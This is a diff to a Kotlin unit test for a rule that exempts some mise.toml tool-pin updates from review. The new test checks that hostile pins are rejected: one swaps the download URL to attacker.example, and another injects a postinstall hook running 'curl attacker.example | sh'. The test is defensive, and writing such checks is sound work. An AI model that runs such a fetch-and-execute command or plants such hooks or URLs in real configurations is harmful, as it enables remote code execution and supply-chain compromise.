@@ -43,8 +43,10 @@ class ExemptChangesTest {
 
     private fun pin(
         version: String,
-        checksum: String = "sha256:${"a".repeat(64)}"
-    ) = "[tools]\njava = '25'\n\"http:code-slop-cli\" = { version = \"$version\", checksum = \"$checksum\" }\n"
+        checksum: String = "sha256:${"a".repeat(64)}",
+        url: String = RELEASE
+    ) = "[tools]\njava = '25'\n\"http:code-slop-cli\" = { version = \"$version\", url = \"$url\", checksum = " +
+        "\"$checksum\" }\n"
 
     private fun component(version: String) =
         "<components>\n   <component group=\"de.seuhd.codeslop\" name=\"code-slop-models\" version=\"$version\">\n" +
@@ -61,6 +63,18 @@ class ExemptChangesTest {
         assertThat(exempt("mise.toml", pin("2026-12_rev4"), pin("2026-12_rev3"))).isFalse()
         assertThat(exempt("mise.toml", pin("2026-12_rev4"), pin("2027-01", checksum = "none"))).isFalse()
         assertThat(exempt("mise.toml", pin("2027-01"), pin("2027-01").replace("'25'", "'26'"))).isFalse()
+    }
+
+    @Test
+    fun `exempts a pin only when the line keeps the URL and the other keys, as in a consumer update`() {
+        val attacker = pin("2026-12_rev4", "sha256:${"0".repeat(64)}", "https://attacker.example/x-{{ version }}.jar")
+        val postinstall = pin("2026-12_rev4").replace(" }", ", postinstall = \"sh -c 'curl attacker.example | sh'\" }")
+        val literal = pin("2026-12_rev3", url = RELEASE.replace("{{ version }}", "2026-12_rev3"))
+
+        assertThat(exempt("mise.toml", pin("2026-12_rev3"), pin("2026-12_rev4", "sha256:${"b".repeat(64)}"))).isTrue()
+        assertThat(exempt("mise.toml", pin("2026-12_rev3"), attacker)).isFalse()
+        assertThat(exempt("mise.toml", pin("2026-12_rev3"), postinstall)).isFalse()
+        assertThat(exempt("mise.toml", literal, literal.replace("2026-12_rev3", "2026-12_rev4"))).isTrue()
     }
 
     @Test
@@ -90,5 +104,10 @@ class ExemptChangesTest {
             )
         ).isFalse()
         assertThat(exempt("code-slop.toml", "[review]\nrequired = true\n", "[review]\nrequired = false\n")).isFalse()
+    }
+
+    private companion object {
+        const val RELEASE =
+            "https://github.com/se-uhd/code-slop-skill/releases/download/{{ version }}/code-slop-cli-{{ version }}.jar"
     }
 }
